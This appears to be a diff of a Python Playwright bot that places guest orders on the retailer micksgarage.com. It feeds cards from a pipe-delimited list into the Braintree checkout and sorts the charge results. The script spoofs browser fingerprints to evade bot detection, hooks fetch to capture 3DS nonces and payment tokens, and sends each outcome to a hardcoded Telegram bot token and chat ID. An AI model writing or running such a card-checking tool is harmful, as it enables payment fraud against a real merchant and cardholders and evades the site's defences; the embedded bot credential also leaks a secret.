@@ -1,9 +1,9 @@
 #!/usr/bin/env python3
 # ============================================================
-#  micks_test.py — v5 — fast + robust
-#  - block analytics (5x faster)
-#  - commit wait (no domcontentloaded)
-#  - 120s timeout
+#  micks_test.py — v6 — fast + robust
+#  - networkidle + editable search
+#  - 60s charge wait with polling
+#  - block analytics
 # ============================================================
 
 import os
@@ -12,7 +12,6 @@ import json
 import time
 import asyncio
 import httpx
-from datetime import datetime
 
 from playwright.async_api import async_playwright
 
@@ -24,9 +23,7 @@ SCREENSHOT_DIR = "screenshots"
 TG_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
 TG_CHAT_ID = "6843321125"
 
-TEST_CARDS = [
-    "5332810000000022|12|2029|123",
-]
+TEST_CARDS = ["5332810000000022|12|2029|123"]
 
 CUSTOMER = {
     "first_name": "Wafa",
@@ -54,11 +51,9 @@ BLOCK_DOMAINS = [
 captured = {
     "payment_method_token": None,
     "nonce": None,
-    "authorization_fingerprint": None,
     "df_reference_id": None,
     "lookup_response": None,
     "charge_response": None,
-    "audit_response": None,
     "redirect_url": None,
 }
 
@@ -105,25 +100,8 @@ async def shot(page, name, caption=""):
 
 INIT_SCRIPT = """
 Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
-Object.defineProperty(navigator, 'plugins', {get: () => [
-    {name: 'Chrome PDF Plugin', filename: 'internal-pdf-viewer'},
-    {name: 'Chrome PDF Viewer', filename: 'mhjfbmdgcfjbbpaeojofohoefgiehjai'},
-    {name: 'Native Client', filename: 'internal-nacl-plugin'},
-]});
-Object.defineProperty(navigator, 'languages', {get: () => ['en-GB', 'en', 'en-US']});
-Object.defineProperty(navigator, 'hardwareConcurrency', {get: () => 8});
-Object.defineProperty(navigator, 'deviceMemory', {get: () => 8});
+Object.defineProperty(navigator, 'languages', {get: () => ['en-GB', 'en']});
 Object.defineProperty(navigator, 'platform', {get: () => 'Win32'});
-Object.defineProperty(navigator, 'vendor', {get: () => 'Google Inc.'});
-
-try {
-    const getParameter = WebGLRenderingContext.prototype.getParameter;
-    WebGLRenderingContext.prototype.getParameter = function(param) {
-        if (param === 37445) return 'Intel Inc.';
-        if (param === 37446) return 'Intel Iris OpenGL Engine';
-        return getParameter.call(this, param);
-    };
-} catch(e) {}
 
 window.__micksCaptured = {
     requests: [],
@@ -140,17 +118,13 @@ const _record = (type, method, url, body, status, response) => {
             body: body ? String(body).substring(0, 3000) : null,
             status, response: response ? String(response).substring(0, 3000) : null,
         });
-
         if (url.includes('/three_d_secure/lookup') && response) {
             window.__micksCaptured.lookup_response = response;
             try {
                 const j = JSON.parse(response);
-                if (j.paymentMethod) {
-                    window.__micksCaptured.nonce = j.paymentMethod.nonce;
-                }
+                if (j.paymentMethod) window.__micksCaptured.nonce = j.paymentMethod.nonce;
             } catch(e){}
         }
-
         if (url.includes('guestbraintreepostpayment') && response) {
             window.__micksCaptured.charge_response = response;
             try {
@@ -176,25 +150,11 @@ window.fetch = function(...args) {
         return res;
     });
 };
-
-const _OrigXHR = window.XMLHttpRequest;
-window.XMLHttpRequest = function() {
-    const xhr = new _OrigXHR();
-    const origOpen = xhr.open;
-    const origSend = xhr.send;
-    let _m = 'GET', _u = '';
-    xhr.open = function(method, url) { _m = method; _u = url; return origOpen.apply(this, arguments); };
-    xhr.send = function(body) {
-        xhr.addEventListener('load', () => { _record('XHR', _m, _u, body, xhr.status, xhr.responseText); });
-        return origSend.apply(this, arguments);
-    };
-    return xhr;
-};
 """
 
 
 async def main():
-    await tg_send_text("🚀 Micks v5 — block analytics + fast load")
+    await tg_send_text("🚀 Micks v6 — networkidle + polling")
     log("start")
 
     async with async_playwright() as pw:
@@ -205,8 +165,6 @@ async def main():
                 "--disable-dev-shm-usage", "--disable-gpu",
                 "--disable-blink-features=AutomationControlled",
                 "--window-size=1280,900",
-                "--disable-web-security",
-                "--disable-features=IsolateOrigins,site-per-process",
             ],
         )
         try:
@@ -223,7 +181,6 @@ async def main():
             )
             await ctx.add_init_script(INIT_SCRIPT)
 
-            # ═══════════════════ BLOCK ANALYTICS ═══════════════════
             async def block_analytics(route):
                 url = route.request.url
                 for d in BLOCK_DOMAINS:
@@ -233,21 +190,18 @@ async def main():
                 await route.continue_()
 
             await ctx.route("**/*", block_analytics)
-
             page = await ctx.new_page()
 
-            # ═══════════════════ PYTHON HOOKS ═══════════════════
             async def on_request(req):
                 url = req.url
                 try:
                     if "guestbraintreepostpayment" in url and req.method == "POST":
                         pd = req.post_data or ""
-                        log(f"→ POST guestbraintreepostpayment")
+                        log(f"→ POST charge")
                         if pd:
                             try:
                                 j = json.loads(pd)
                                 captured["payment_method_token"] = j.get("PaymentMethodToken")
-                                log(f"  token: {captured['payment_method_token']}")
                             except Exception:
                                 pass
                 except Exception:
@@ -263,16 +217,14 @@ async def main():
                             j = json.loads(txt)
                             captured["lookup_response"] = j
                             pm = j.get("paymentMethod", {})
-                            nonce = pm.get("nonce")
-                            captured["nonce"] = nonce
+                            captured["nonce"] = pm.get("nonce")
                             tds = pm.get("threeDSecureInfo", {})
-                            log(f"  nonce: {nonce}")
+                            log(f"  nonce: {captured['nonce']}")
                             log(f"  status: {tds.get('status')}")
                             await tg_send_text(
-                                f"← 3DS lookup ({resp.status})\n"
-                                f"nonce: {nonce}\n"
-                                f"status: {tds.get('status')}\n"
-                                f"liabilityShifted: {tds.get('liabilityShifted')}"
+                                f"← 3DS ({resp.status})\n"
+                                f"nonce: {captured['nonce']}\n"
+                                f"status: {tds.get('status')}"
                             )
                         except Exception:
                             pass
@@ -291,7 +243,7 @@ async def main():
                             classified = classify_micks(status, ec, emsg)
                             log(f"  → {classified}")
                             await tg_send_text(
-                                f"← charge ({resp.status})\n"
+                                f"← charge\n"
                                 f"Status: {status}\n"
                                 f"ErrorCode: {ec}\n"
                                 f"Message: {emsg}\n"
@@ -305,10 +257,14 @@ async def main():
             page.on("request", on_request)
             page.on("response", on_response)
 
-            # ═══════════════════ STEP 1: OPEN (commit — fast) ═══════════════════
+            # STEP 1: OPEN
             log("opening micksgarage.com")
-            await page.goto(MICKS_URL, wait_until="commit", timeout=120000)
-            await page.wait_for_timeout(5000)
+            await page.goto(MICKS_URL, wait_until="domcontentloaded", timeout=90000)
+            try:
+                await page.wait_for_load_state("networkidle", timeout=60000)
+            except Exception:
+                log("networkidle timeout — continuing")
+            await page.wait_for_timeout(3000)
 
             # close cookie banner
             try:
@@ -324,15 +280,18 @@ async def main():
 
             await shot(page, "01_home", "01 — Home")
 
-            # ═══════════════════ STEP 2: SEARCH + ADD ═══════════════════
+            # STEP 2: SEARCH — wait editable
             log("searching product...")
             try:
                 search = page.locator('input[type="search"], input[placeholder*="Search" i]').first
                 if await search.count() > 0:
+                    await search.wait_for(state="visible", timeout=30000)
+                    await search.wait_for(state="editable", timeout=30000)
                     await search.click()
                     await search.fill("Gripster Skins Thick Orange Nitrile Gloves")
                     await search.press("Enter")
                     await page.wait_for_timeout(4000)
+                    log("✓ search submitted")
             except Exception as e:
                 log(f"search err: {e}")
 
@@ -354,10 +313,14 @@ async def main():
             except Exception as e:
                 log(f"add err: {e}")
 
-            # ═══════════════════ STEP 3: BASKET → ISLE OF MAN ═══════════════════
+            # STEP 3: BASKET → ISLE OF MAN
             log("going to basket")
-            await page.goto(BASKET_URL, wait_until="commit", timeout=120000)
-            await page.wait_for_timeout(4000)
+            await page.goto(BASKET_URL, wait_until="domcontentloaded", timeout=90000)
+            try:
+                await page.wait_for_load_state("networkidle", timeout=30000)
+            except Exception:
+                pass
+            await page.wait_for_timeout(3000)
 
             log("changing shipping to Isle of Man")
             try:
@@ -385,9 +348,9 @@ async def main():
             except Exception as e:
                 log(f"shipping err: {e}")
 
-            await shot(page, "02_basket", "02 — Basket (Isle of Man)")
+            await shot(page, "02_basket", "02 — Basket")
 
-            # ═══════════════════ STEP 4: CHECKOUT → GUEST ═══════════════════
+            # STEP 4: CHECKOUT → GUEST
             log("clicking Checkout")
             try:
                 checkout_btn = page.locator('button:has-text("Checkout"), a:has-text("Checkout")').first
@@ -428,7 +391,7 @@ async def main():
                         return false;
                     }""")
                     if found:
-                        log("✓ clicked Guest Checkout (js)")
+                        log("✓ clicked (js)")
                         guest_clicked = True
                 except Exception:
                     pass
@@ -439,9 +402,9 @@ async def main():
                 return
 
             await page.wait_for_timeout(5000)
-            await shot(page, "04_checkout", "04 — Secure Checkout")
+            await shot(page, "04_checkout", "04 — Checkout")
 
-            # ═══════════════════ STEP 5: FILL FORM ═══════════════════
+            # STEP 5: FILL
             log("filling form")
             async def fill_field(selectors, value):
                 for sel in selectors:
@@ -470,22 +433,22 @@ async def main():
             await fill_field(['input[name="PostCode"]', 'input[placeholder*="Post" i]'], CUSTOMER["postcode"])
             await page.wait_for_timeout(1500)
 
-            log("selecting Card payment method")
+            log("selecting Card")
             try:
                 for sel in ['button:has-text("Card")', 'label:has-text("Card")', 'div:has-text("Card")', 'input[value="Card"]']:
                     btn = page.locator(sel).first
                     if await btn.count() > 0:
                         await btn.click()
                         await page.wait_for_timeout(2000)
-                        log(f"✓ selected Card")
+                        log("✓ Card selected")
                         break
             except Exception as e:
-                log(f"card select err: {e}")
+                log(f"card err: {e}")
 
-            await shot(page, "05_form_filled", "05 — Form + Card")
+            await shot(page, "05_form", "05 — Form")
 
-            # ═══════════════════ STEP 6: BRAINTREE DROP-IN ═══════════════════
-            log("waiting for Braintree Drop-in")
+            # STEP 6: BRAINTREE
+            log("waiting for Braintree")
             bt_frame = None
             for _ in range(40):
                 for f in page.frames:
@@ -511,7 +474,7 @@ async def main():
 
             await shot(page, "06_braintree", "06 — Braintree")
 
-            # ═══════════════════ STEP 7: FILL CARD ═══════════════════
+            # STEP 7: FILL CARD
             if bt_frame:
                 card_full = TEST_CARDS[0]
                 parts = card_full.split("|")
@@ -542,9 +505,9 @@ async def main():
                 await fill_card(['input[name="cvv"]', 'input[name="cvc"]',
                                 'input[autocomplete="cc-csc"]', '#cvv'], cvv)
                 await page.wait_for_timeout(1000)
-                await shot(page, "07_card_filled", "07 — Card filled")
+                await shot(page, "07_card", "07 — Card")
 
-            # ═══════════════════ STEP 8: PLACE ORDER ═══════════════════
+            # STEP 8: PLACE ORDER
             log("clicking Place Order")
             try:
                 for sel in [
@@ -564,48 +527,43 @@ async def main():
             except Exception as e:
                 log(f"pay err: {e}")
 
-            # ═══════════════════ STEP 9: WAIT + REDIRECT ═══════════════════
-            log("waiting for 3DS + charge (up to 90s)...")
-            await tg_send_text("⏳ waiting for 3DS + charge...")
-            await page.wait_for_timeout(25000)
-            await shot(page, "08_after_pay", "08 — After pay")
-            await page.wait_for_timeout(25000)
+            # STEP 9: POLL — 60s MAX
+            log("polling for charge (60s max)...")
+            await tg_send_text("⏳ polling for charge...")
+            for i in range(12):
+                await page.wait_for_timeout(5000)
+                try:
+                    page_data = await page.evaluate("() => window.__micksCaptured || null")
+                    if page_data:
+                        if page_data.get("charge_response"):
+                            log(f"✓ charge captured at {(i+1)*5}s")
+                            cr = page_data["charge_response"]
+                            captured["charge_response"] = json.loads(cr) if isinstance(cr, str) else cr
+                        if page_data.get("lookup_response") and not captured["lookup_response"]:
+                            lr = page_data["lookup_response"]
+                            captured["lookup_response"] = json.loads(lr) if isinstance(lr, str) else lr
+                        if page_data.get("nonce") and not captured["nonce"]:
+                            captured["nonce"] = page_data["nonce"]
+                        if page_data.get("payment_method_token") and not captured["payment_method_token"]:
+                            captured["payment_method_token"] = page_data["payment_method_token"]
+                        if captured["charge_response"]:
+                            break
+                except Exception:
+                    pass
 
-            # read window.__micksCaptured
-            try:
-                page_data = await page.evaluate("() => window.__micksCaptured || null")
-                if page_data:
-                    log("✓ window.__micksCaptured read")
-                    if page_data.get("charge_response") and not captured["charge_response"]:
-                        cr = page_data["charge_response"]
-                        captured["charge_response"] = json.loads(cr) if isinstance(cr, str) else cr
-                    if page_data.get("lookup_response") and not captured["lookup_response"]:
-                        lr = page_data["lookup_response"]
-                        captured["lookup_response"] = json.loads(lr) if isinstance(lr, str) else lr
-                    if page_data.get("nonce") and not captured["nonce"]:
-                        captured["nonce"] = page_data["nonce"]
-                    if page_data.get("payment_method_token") and not captured["payment_method_token"]:
-                        captured["payment_method_token"] = page_data["payment_method_token"]
-            except Exception as e:
-                log(f"evaluate err: {e}")
+            await shot(page, "08_final", "08 — Final")
 
-            cur_url = page.url or ""
-            captured["redirect_url"] = cur_url
-            log(f"final url: {cur_url[:200]}")
-            await shot(page, "09_final", "09 — Final")
-
-            # ═══════════════════ FINAL ═══════════════════
+            # FINAL
             charge = captured["charge_response"] if isinstance(captured["charge_response"], dict) else {}
             summary = {
                 "payment_method_token": captured["payment_method_token"],
                 "nonce": captured["nonce"],
-                "df_reference_id": captured["df_reference_id"],
                 "charge_status": charge.get("Status"),
                 "charge_error_code": charge.get("ErrorDetails", {}).get("ErrorCode") if charge else None,
                 "charge_error_message": charge.get("ErrorDetails", {}).get("ErrorMessage") if charge else None,
                 "transaction_id": charge.get("TransactionID") if charge else None,
                 "order_id": charge.get("OrderID") if charge else None,
-                "redirect_url": captured["redirect_url"],
+                "url": page.url[:200],
             }
             log(f"FINAL: {json.dumps(summary, indent=2)}")
             await tg_send_text(f"=== FINAL ===\n{json.dumps(summary, indent=2)}")
